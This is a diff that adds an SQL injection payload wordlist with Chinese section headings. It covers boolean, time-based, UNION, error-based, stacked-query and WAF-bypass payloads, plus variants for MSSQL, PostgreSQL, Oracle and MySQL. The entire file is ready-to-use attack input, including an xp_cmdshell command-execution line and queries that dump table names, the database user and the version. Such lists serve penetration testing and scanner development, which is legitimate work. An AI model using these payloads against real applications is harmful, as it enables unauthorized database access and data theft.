@@ -1,0 +1,221 @@
+# 基础SQL注入payload
+'
+''
+"
+""
+-1
+-0
+,111
+,1
+
+# 布尔型注入
+' OR '1'='1
+' OR '1'='1' --
+' OR '1'='1' /*
+') OR ('1'='1
+') OR '1'='1' --
+') OR '1'='1' /*
+" OR "1"="1
+" OR "1"="1" --
+" OR "1"="1" /*
+") OR ("1"="1
+") OR "1"="1" --
+") OR "1"="1" /*
+1 OR 1=1
+1 OR 1=1--
+1 OR 1=1/*
+1 OR SLEEP(3)
+
+# 时间延迟注入
+1' AND SLEEP(3)='1
+1' OR SLEEP(3) -- 
+1) AND (SELECT 1 FROM (SELECT(SLEEP(3)))a) --
+' OR SLEEP(3) --
+";WAITFOR DELAY '0:0:3'--
+'||SLEEP(3)||'
+'||(SELECT pg_sleep(3))||'
+') OR SLEEP(3) AND ('1'='1
+
+# 联合查询注入
+0) UNION SELECT NULL --
+0) UNION SELECT 1,2 --
+0) UNION SELECT 1,2,3 --
+' UNION SELECT NULL --
+' UNION SELECT 1,2 --
+' UNION SELECT 1,2,3 --
+') UNION SELECT NULL --
+') UNION SELECT 1,2 --
+') UNION SELECT 1,2,3 --
+' AND 1=2 UNION SELECT NULL --
+' AND 1=2 UNION SELECT 1,2 --
+' AND 1=2 UNION SELECT 1,2,3 --
+') AND '1'='2 UNION SELECT 1,2 --
+
+# 错误注入
+'||UTL_INADDR.GET_HOST_NAME(''||(SELECT banner FROM v$version WHERE ROWNUM=1))||'
+') AND 1=(SELECT COUNT(*) FROM information_schema.tables)--
+
+# 绕过WAF的高级payload
+' OR 1=1#
+' OR 1=1/*
+' OR 1=1-- -
+' OR 1=1;%00
+' OR 1=1'#
+' OR 1=1'/*
+' OR 1=1'-- -
+' OR 1=1' OR '1'='1
+' OR 1=1' OR '1'='1'/*
+' OR 1=1' OR '1'='1'-- -
+' OR 1=1' OR '1'='1'#
+
+# 绕过过滤器的payload
+' OR 3=3-- 
+' OR 3=3/*
+' OR 3=3#
+' OR 3>2/*
+' OR 3>2--
+' OR 3>2#
+' OR 1=1/*
+' OR 1=1/*
+' OR 1=1/*
+' OR 1=1/*
+' OR 1=1/*
+' OR 1=1/*
+' OR 1=1/*
+' OR 1=1/*
+' OR 1=1/*
+' OR 1=1/*
+
+# 空字节绕过
+' /*!OR*/ 1=1 --
+' /*!OR*/ 1=1 /*
+' /*!OR*/ 1=1 #
+
+# 多重编码绕过
+%27%20OR%201=1
+%27%20OR%201=1--
+%27%20OR%201=1/*
+%27%20OR%201=1%23
+
+# 注释绕过
+'/**/OR/**/1=1--
+'/**/OR/**/1=1/*
+'/**/OR/**/1=1#
+'/*!OR*/1=1--
+'/*!OR*/1=1/*
+'/*!OR*/1=1#
+
+# 空格替换绕过
+'OR/**/1=1--
+'OR/**/1=1/*
+'OR/**/1=1#
+'OR%091=1--
+'OR%091=1/*
+'OR%091=1#
+'OR%0A1=1--
+'OR%0A1=1/*
+'OR%0A1=1#
+'OR%0D1=1--
+'OR%0D1=1/*
+'OR%0D1=1#
+'OR%0C1=1--
+'OR%0C1=1/*
+'OR%0C1=1#
+
+# 字符串拼接绕过
+'+' OR '1'='1
+'-' OR '1'='1
+'||' OR '1'='1
+'&&' OR '1'='1
+
+# 双重注入
+' AND (SELECT COUNT(*) FROM (SELECT 1 UNION SELECT 2)x GROUP BY CONCAT((SELECT user()),FLOOR(RAND(0)*2))) --
+
+# 基于报错的注入
+' AND (SELECT * FROM (SELECT(SLEEP(3)))a) --
+' AND (SELECT * FROM (SELECT(EXTRACTVALUE(1,CONCAT(0x7e,(SELECT user())))))b) --
+' AND (SELECT * FROM (SELECT(UPDATETEXT(1,1,1,1)))c) --
+' AND (SELECT * FROM (SELECT(COALESCE(CAST(1 AS NCHAR),1)))d) --
+
+# 绕过引号过滤
+1 AND SLEEP(3)
+1 AND (SELECT 1 FROM DUAL WHERE 1=1 AND SLEEP(3))
+1 AND (SELECT COUNT(*) FROM information_schema.tables WHERE table_schema=DATABASE() AND SLEEP(3))
+
+# 基于时间的盲注
+' AND SLEEP(3)--
+' AND SLEEP(3)/*
+' AND SLEEP(3)#
+' OR SLEEP(3)--
+' OR SLEEP(3)/*
+' OR SLEEP(3)#
+
+# 堆叠查询
+'; WAITFOR DELAY '00:00:05'--
+'; SELECT SLEEP(5)--
+'; EXEC xp_cmdshell('ping 127.0.0.1')--
+
+# 双重查询注入
+' AND (SELECT * FROM (SELECT COUNT(*),CONCAT((SELECT (SELECT CONCAT(CAST(DATABASE() AS CHAR),0x7e,CAST(VERSION() AS CHAR))) FROM INFORMATION_SCHEMA.TABLES LIMIT 0,1),FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.CHARACTER_SETS GROUP BY x)a) AND '
+
+# 特殊字符绕过
+' XOR 1=1--
+' XOR 1=0--
+' OR NOT 1=2--
+' OR NOT 1=1--
+
+# 变形绕过
+' OR 'a'='a'-- 
+' OR 'a'='a'/*
+' OR 'a'='a'#
+' OR 'a'='a'-- -
+' OR 'a'='a'-- - - 
+
+# 嵌套绕过
+' OR (1=1)--
+' OR (1=1)/*
+' OR (1=1)#
+' OR (1>0)--
+' OR (1>0)/*
+' OR (1>0)#
+
+# 基于UNION的复杂绕过
+' UNION SELECT 1,2,3,4,5,6,7,8,9,10--
+' UNION SELECT NULL,NULL,NULL,NULL,NULL--
+' UNION SELECT 1,group_concat(table_name),3 FROM information_schema.tables WHERE table_schema=database()--
+
+# 空格替代字符
+'OR(1=1)--
+'OR(1=1)/*
+'OR(1=1)#
+'OR(1=1)OR'
+'OR(1=1)AND'
+
+# 高级绕过技术
+' OR 1=IF(1=1,1,0)--
+' OR 1=CASE WHEN 1=1 THEN 1 ELSE 0 END--
+' OR 1=(SELECT 1 FROM DUAL WHERE 1=1)--
+' OR 1=(SELECT 1 FROM DUAL WHERE SLEEP(3))--
+
+# MSSQL特定绕过
+'; WAITFOR DELAY '00:00:05'--
+'; DECLARE @S VARCHAR(4000); SET @S=''; WAITFOR DELAY ''0:0:5''; EXEC(@S);--
+
+# PostgreSQL特定绕过
+'); SELECT pg_sleep(5);--
+'); SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END;--
+
+# Oracle特定绕过
+' OR 1=(SELECT 1 FROM DUAL WHERE 1=1 AND (SELECT 1 FROM DUAL WHERE 1=1))--
+' OR 1=(SELECT 1 FROM DUAL WHERE 1=1 AND (SELECT DBMS_PIPE.RECEIVE_MESSAGE(CHR(98)||CHR(98)||CHR(98),5) FROM DUAL))--
+
+# MySQL特定绕过
+' OR 1=1 AND SLEEP(5)--
+' OR 1=1 AND BENCHMARK(5000000,MD5(1))--
+' OR 1=1 AND (SELECT 1 FROM DUAL WHERE 1=1 AND SLEEP(5))--
+
+# 基于条件的注入
+' AND IF(1=1,SLEEP(5),0)--
+' AND IF(1=1,1,0)--
+' AND CASE WHEN 1=1 THEN 1 ELSE 0 END--
+' AND CASE WHEN 1=1 THEN SLEEP(5) ELSE 0 END--
